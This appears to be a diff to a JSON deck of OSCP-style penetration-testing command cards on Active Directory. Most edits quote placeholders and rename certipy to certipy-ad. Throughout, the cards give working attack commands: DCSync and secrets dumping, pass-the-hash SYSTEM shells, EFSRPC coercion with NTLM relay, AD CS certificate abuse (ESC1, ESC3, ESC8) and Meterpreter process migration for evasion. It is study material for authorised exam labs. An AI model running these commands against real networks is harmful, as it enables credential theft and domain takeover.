+    "cmd": "impacket-secretsdump domain.local/admin@$IP -hashes :'<NTLM_HASH>'",
     "explanation": "Same DCSync driven by an NT hash instead of a password — note the leading colon, which leaves the LM half empty",
     "note": "Replace <NTLM_HASH> with the NT half only. The leading colon is required."
    },
@@ -15574,7 +15556,7 @@
   "description": "You need proof from EACH machine in the AD set, not just the DC. Go back and capture proof from intermediate hosts too.",
   "commands": [
    {
-    "cmd": "impacket-psexec domain.local/Administrator@$IP -hashes :<HASH>",
+    "cmd": "impacket-psexec domain.local/Administrator@$IP -hashes :'<HASH>'",
     "explanation": "Get a SYSTEM shell on one AD machine with the Administrator hash. Repeat per host, with $IP set to each in turn — note the leading colon before <HASH>"
    },
    {
@@ -15954,7 +15936,7 @@
     "explanation": "DCSync as the DC's own machine account with an empty password. Capture the full dump, including the machine account's existing hex password, which is what you need for the restore"
    },
    {
-    "cmd": "python3 restorepassword.py domain.local/dc01@dc01 -target-ip $IP -hexpass <ORIGINAL_HEX>",
+    "cmd": "python3 restorepassword.py domain.local/dc01@dc01 -target-ip $IP -hexpass '<ORIGINAL_HEX>'",
     "explanation": "Restore the original machine account password from the hex value in the dump. This is not optional — until it succeeds the DC is in a broken state"
    }
   ],
@@ -16149,7 +16131,7 @@
     "explanation": "Then coerce: ask the DC's MS-EFSRPC interface to touch a path on your host, which makes it authenticate to you as its own machine account. No credential needed, which is why this is worth trying first"
    },
    {
-    "cmd": "certipy auth -pfx dc01.pfx -dc-ip $DC_IP",
+    "cmd": "certipy-ad auth -pfx dc01.pfx -dc-ip $DC_IP",
     "explanation": "Authenticate with the certificate the relay captured and read back the DC machine account's NT hash, which is then a DCSync credential"
    }
   ],
@@ -16235,7 +16217,6 @@
   "conditional": {
    "when": "there is somewhere worth relaying to — in practice an AD CS web enrollment endpoint (ESC8) — AND the DC still answers one of the coercion RPC interfaces. MS-EFSRPC coercion was restricted from August 2021 onward, so check with credentials and with DFS before concluding coercion is dead"
   },
-  "install": "PetitPotam.py (https://github.com/topotam/PetitPotam) and dfscoerce.py (https://github.com/Wh04m1001/DFSCoerce) are not installed; nor is Coercer. impacket-ntlmrelayx is present, and the certipy binary here is certipy-ad 5.1.0, not certipy.",
   "scope": "domain"
  },
  {
@@ -16576,15 +16557,15 @@
   "description": "Active Directory Certificate Services has 8+ escalation paths. ESC1 (enrollee supplies SAN) and ESC8 (HTTP enrollment relay) are the most common. Certipy automates finding and exploiting them all.",
   "commands": [
    {
-    "cmd": "certipy find -u user@domain.local -p 'password' -dc-ip $DC_IP -vulnerable -stdout",
+    "cmd": "certipy-ad find -u user@domain.local -p 'password' -dc-ip $DC_IP -vulnerable -stdout",
     "explanation": "Always first: enumerate the CA and every template, and let certipy name the ESC for each thing it considers vulnerable. This output selects which command below is the right one"
    },
    {
-    "cmd": "certipy req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-Name' -template 'VulnTemplate' -upn administrator@domain.local",
+    "cmd": "certipy-ad req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-Name' -template 'VulnTemplate' -upn administrator@domain.local",
     "explanation": "ESC1: the template lets the enrollee supply the Subject Alternative Name, so request a client-auth certificate carrying the administrator's UPN"
    },
    {
-    "cmd": "certipy auth -pfx administrator.pfx -dc-ip $DC_IP",
+    "cmd": "certipy-ad auth -pfx administrator.pfx -dc-ip $DC_IP",
     "explanation": "Whichever path produced a .pfx: authenticate over PKINIT and read back the account's NT hash for reuse"
    }
   ],
@@ -16660,12 +16641,12 @@
   ],
   "alternatives": [
    {
-    "cmd": "certipy req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-Name' -template 'VulnTemplate' -on-behalf-of 'domain\\administrator'",
+    "cmd": "certipy-ad req -u user@domain.local -p 'password' -dc-ip $DC_IP -ca 'CA-Name' -template 'VulnTemplate' -on-behalf-of 'domain\\administrator'",
     "explanation": "ESC3: the template is an enrollment agent template, so request a certificate on behalf of another principal instead of naming a SAN",
     "note": "Only applies when find reports ESC3. Needs the enrollment agent certificate first in some configurations."
    },
    {
-    "cmd": "certipy relay -target http://ca-server/certsrv/certfnsh.asp -ca 'CA-Name' -template DomainController",
+    "cmd": "certipy-ad relay -target http://ca-server/certsrv/certfnsh.asp -ca 'CA-Name' -template DomainController",
     "explanation": "ESC8: relay NTLM authentication to the CA's HTTP enrollment endpoint and get a certificate as the coerced machine account",
     "note": "Only applies when find reports ESC8, which requires HTTP or HTTPS web enrollment to be enabled. Pair it with a coercion primitive from the coercion card. In Certipy 5 the -target takes protocol://host — the certsrv path is appended by the tool, so a full URL to certfnsh.asp is the ntlmrelayx form, not certipy's."
    }
@@ -16673,7 +16654,6 @@
   "conditional": {
    "when": "AD CS is deployed and certipy find reports at least one template or CA misconfiguration. Which ESC applies is decided by that output, not chosen in advance — if nothing is flagged, none of them apply"
   },
-  "install": "The Kali package installs the binary as certipy-ad (5.1.0 here), not certipy, so these commands need that name. Install with `sudo apt install certipy-ad` if it is missing.",
   "scope": "domain"
  },
  {
@@ -18744,7 +18724,7 @@
   "description": "Running inside a legitimate process helps avoid detection. On the OSCP, this is mainly useful with Meterpreter on your one allowed machine.",
   "commands": [
    {
-    "cmd": "migrate <PID>",
+    "cmd": "migrate '<PID>'",
     "explanation": "⚠️ Meterpreter: migrate into another process (pick svchost.exe or explorer.exe)"
    },
    {
@@ -18752,7 +18732,7 @@
     "explanation": "⚠️ Meterpreter: list processes to find a stable target for migration"
    },
    {
-    "cmd": "execute -H -f notepad.exe && migrate <NEW_PID>",
+    "cmd": "execute -H -f notepad.exe && migrate '<NEW_PID>'",
     "explanation": "⚠️ Meterpreter: spawn hidden notepad and migrate into it for stability"
    },
    {
@@ -19163,7 +19143,7 @@
     "note": "Read the password policy before spraying, and keep the host list strictly inside the exam's AD set."
    },
    {
-    "cmd": "certipy find -u user@domain.local -p password -dc-ip $IP -vulnerable",
+    "cmd": "certipy-ad find -u user@domain.local -p password -dc-ip $IP -vulnerable",
     "explanation": "Certificate-template enumeration for vulnerable templates",
     "note": "-dc-ip $IP is wrong for a domain query - put the DC address in, as $DC_IP, or this asks the wrong host and returns nothing."
    }
@@ -19213,7 +19193,7 @@
     "note": "SYSVOL is a domain query: run this against $DC_IP rather than $IP."
    },
    {
-    "cmd": "impacket-secretsdump domain.local/admin:password@<COMPROMISED_HOST>",
+    "cmd": "impacket-secretsdump domain.local/admin:password@'<COMPROMISED_HOST>'",
     "explanation": "Dump secrets from every host you have already compromised - cached domain credentials are how the chain continues",
     "note": "<COMPROMISED_HOST> is a placeholder, not a substitution token."
    },
@@ -19222,8 +19202,7 @@
     "explanation": "Enumerate and download readable shares on every host - scripts, configs and backups are where passwords sit",
     "note": "<IP> is a placeholder here. Download into an empty directory and treat the files as untrusted."
    }
-  ],
-  "install": "certipy is not in stock Kali. Install with: pipx install certipy-ad"
+  ]
  },
  {
   "id": "v3-strat-2",
@@ -19352,7 +19331,7 @@
   "interpretation": "Before any of this, be sure of two things: that this is the machine you have decided to spend the allowance on, and that you have written down which machine and when. The official restriction is that Metasploit and the Meterpreter payload may be used against only ONE target machine of your choosing, and that automated exploitation frameworks are otherwise not permitted on exam targets. Confirm the current wording in the official OSCP exam guide and treat it, not this card, as authoritative. This card's position is that catching an msfvenom payload with exploit/multi/handler spends the allowance while catching a stageless payload with nc does not. That is the conservative reading and it is the one to work with, because assuming it counts costs you only convenience. Selecting a Meterpreter payload is not ambiguous under any reading: that is the restricted use, on that machine. Practically: msfconsole has no command chaining, so the multi-line entries here are one command per line, and run the handler as a background job so you keep the console. Keep the machine you used it on consistent between your notes and your report.",
   "alternatives": [
    {
-    "cmd": "search <service_name>",
+    "cmd": "search '<service_name>'",
     "explanation": "Search for a module by service name or CVE. <service_name> is a placeholder"
    },
    {
